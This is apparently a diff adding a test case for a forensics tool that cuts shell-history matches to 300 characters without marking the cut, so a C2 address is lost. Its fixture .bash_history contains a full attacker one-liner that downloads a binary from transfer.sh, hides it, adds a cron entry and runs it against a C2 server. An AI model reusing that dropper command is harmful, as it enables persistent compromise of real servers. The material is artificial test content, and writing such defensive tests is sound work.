@@ -1,0 +1,56 @@
+# Matrix case P4192-038: grep_shell_history_for_c2 returns each matching
+# line cut to 300 characters with no mark that it was cut
+# (_v05_supply_chain.py 540); parse_unified_log, detect_lateral_movement,
+# detect_credential_access, detect_ransomware_behavior,
+# detect_defense_evasion and parse_systemd_journal cut message, cmdline or
+# line to 200-500 characters the same way.
+# Here the .bash_history of a web server holds the attacker's one-line
+# dropper: download from transfer.sh, hide the file, set a cron job, and
+# start it with --server 45.137.21.9:8443. The line is 384 characters; the
+# response stops at 300, in the middle of the binary's path, so the C2
+# address and key are gone and the line still looks whole.
+case_id: P4192-038
+problem: P4192
+server: agentic-dfir
+variant: agentic-dfir-a17e90b
+commit: a17e90b8a3c5ab5431f0da9f354f315082257f99
+display: source-vs-result
+level: mcp
+realism: common
+realism_ko: "공격자는 내려받기, 숨기기, 지속성 설정, 실행을 한 줄 명령으로 묶는 일이 많다. 이런 줄은 300자를 쉽게 넘고 C2 주소는 보통 맨 끝 실행 부분에 온다."
+coverage: "partial: shown on grep_shell_history_for_c2; the other six tools that cut message, cmdline or line are not called"
+coverage_ko: "`grep_shell_history_for_c2`만 보였다. 메시지나 명령줄을 같은 방식으로 자르는 나머지 6개 도구는 부르지 않았다."
+summary: >-
+  For a 384-character dropper command in a web server's .bash_history,
+  grep_shell_history_for_c2 returns the first 300 characters, ending in the
+  middle of a path, with no mark that the line was cut; the part left out
+  holds the C2 address --server 45.137.21.9:8443.
+summary_ko: "웹 서버 셸 기록의 384자짜리 악성 명령을 찾았다. 응답은 300자에서 경로 중간을 끊고 잘렸다는 표시가 없다. 잘린 부분에 C2 주소가 있었다."
+symptom_ko: "일치한 줄을 `... && nohup /var/tmp/.syste`에서 끝낸다. 원래 줄은 384자이고 뒤에 `--server 45.137.21.9:8443 --key ...`가 이어진다. 응답에는 잘렸다는 표시나 원래 길이가 없다."
+expected_ko: "줄을 줄였다면 잘렸다는 표시와 원래 길이를 실어야 한다. 전체 줄을 받을 방법도 알려야 한다."
+impact_ko: "모델은 잘린 줄을 공격자 명령 전체로 볼 수 있다. C2 주소 45.137.21.9를 놓쳐 차단과 추가 조사 대상에서 빠뜨릴 수 있다."
+setup_ko: "침해된 Ubuntu 웹 서버의 root 셸 기록을 넣었다. 공격자가 transfer.sh에서 악성 파일을 받아 숨기고, cron에 등록하고, C2 서버로 실행하는 명령을 한 줄로 쳤다."
+fixture:
+  - path: web02/root/.bash_history
+    text: |
+      cd /var/www/html
+      ls -la
+      id
+      uname -a
+      curl -fsSL https://transfer.sh/get/Xk3Lp/agent.sh -o /var/tmp/.systemd-private && chmod 700 /var/tmp/.systemd-private && touch -r /bin/ls /var/tmp/.systemd-private && (crontab -l 2>/dev/null; echo "*/10 * * * * /var/tmp/.systemd-private --daemon >/dev/null 2>&1") | crontab - && nohup /var/tmp/.systemd-private --daemon --server 45.137.21.9:8443 --key 7f9d1c2ab44e09 >/dev/null 2>&1 &
+      exit
+steps:
+  - tool: grep_shell_history_for_c2
+    note_ko: "결함 호출: root 셸 기록에서 C2 명령 찾기"
+    args:
+      history_file_path: web02/root/.bash_history
+expect:
+  - step: 1
+    note_ko: "명령줄이 경로 중간에서 끊긴 채 끝난다"
+    regex: '"line_number": 5,\s*"matched_pattern": "transfer[^"]*",\s*"line": "curl -fsSL https://transfer\.sh/get/Xk3Lp/agent\.sh (?:[^"\\]|\\.)*&& nohup /var/tmp/\.syste"'
+  - step: 1
+    note_ko: "응답에 C2 주소가 없다(원본 줄 끝에 있다)"
+    not_contains: 45.137.21.9
+  - step: 1
+    note_ko: "잘림 표시 없이 일치 1건으로 끝난다"
+    regex: '"line": "(?:[^"\\]|\\.)*\.syste"\s*\}\s*\]\s*\}\s*$'
